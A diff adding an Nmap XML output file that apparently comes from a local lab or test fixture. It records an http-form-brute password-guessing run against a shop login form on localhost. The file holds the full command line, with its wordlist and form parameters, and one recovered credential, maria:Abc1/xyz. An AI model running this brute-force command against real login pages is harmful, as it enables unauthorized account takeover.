@@ -1,0 +1,29 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE nmaprun>
+<?xml-stylesheet href="file:///usr/share/nmap/nmap.xsl" type="text/xsl"?>
+<!-- Nmap 7.98 scan initiated Wed Dec 30 14:18:31 2026 as: nmap -sT -Pn -p80 -&#45;script http-form-brute -&#45;script-args http-form-brute.path=/conta/entrar,http-form-brute.uservar=usuario,http-form-brute.passvar=senha,http-form-brute.onfailure=inv&#xc3;&#xa1;lidos,userdb=usuarios.txt,passdb=senhas.txt,brute.firstonly=false -oN saidas/nmap-7.98-senhas.txt -oX saidas/nmap-7.98-senhas-xml.txt loja.exemplo -->
+<nmaprun scanner="nmap" args="nmap -sT -Pn -p80 -&#45;script http-form-brute -&#45;script-args http-form-brute.path=/conta/entrar,http-form-brute.uservar=usuario,http-form-brute.passvar=senha,http-form-brute.onfailure=inv&#xc3;&#xa1;lidos,userdb=usuarios.txt,passdb=senhas.txt,brute.firstonly=false -oN saidas/nmap-7.98-senhas.txt -oX saidas/nmap-7.98-senhas-xml.txt loja.exemplo" start="1798640311" startstr="Wed Dec 30 14:18:31 2026" version="7.98" xmloutputversion="1.05">
+<scaninfo type="connect" protocol="tcp" numservices="1" services="80"/>
+<verbose level="0"/>
+<debugging level="0"/>
+<host starttime="1798640311" endtime="1798640313"><status state="up" reason="user-set" reason_ttl="0"/>
+<address addr="127.0.0.1" addrtype="ipv4"/>
+<hostnames>
+<hostname name="loja.exemplo" type="user"/>
+<hostname name="localhost" type="PTR"/>
+</hostnames>
+<ports><port protocol="tcp" portid="80"><state state="open" reason="syn-ack" reason_ttl="0"/><service name="http" method="table" conf="3"/><script id="http-form-brute" output="&#xa;  Accounts: &#xa;    maria:Abc1/xyz - Valid credentials&#xa;  Statistics: Performed 11 guesses in 2 seconds, average tps: 5.5"><table key="Accounts">
+<table>
+<elem key="state">Valid credentials</elem>
+<elem key="username">maria</elem>
+<elem key="password">Abc1/xyz</elem>
+</table>
+</table>
+<elem key="Statistics">Performed 11 guesses in 2 seconds, average tps: 5.5</elem>
+</script></port>
+</ports>
+<times srtt="13" rttvar="5000" to="100000"/>
+</host>
+<runstats><finished time="1798640313" timestr="Wed Dec 30 14:18:33 2026" summary="Nmap done at Wed Dec 30 14:18:33 2026; 1 IP address (1 host up) scanned in 1.36 seconds" elapsed="1.36" exit="success"/><hosts up="1" down="0" total="1"/>
+</runstats>
+</nmaprun>
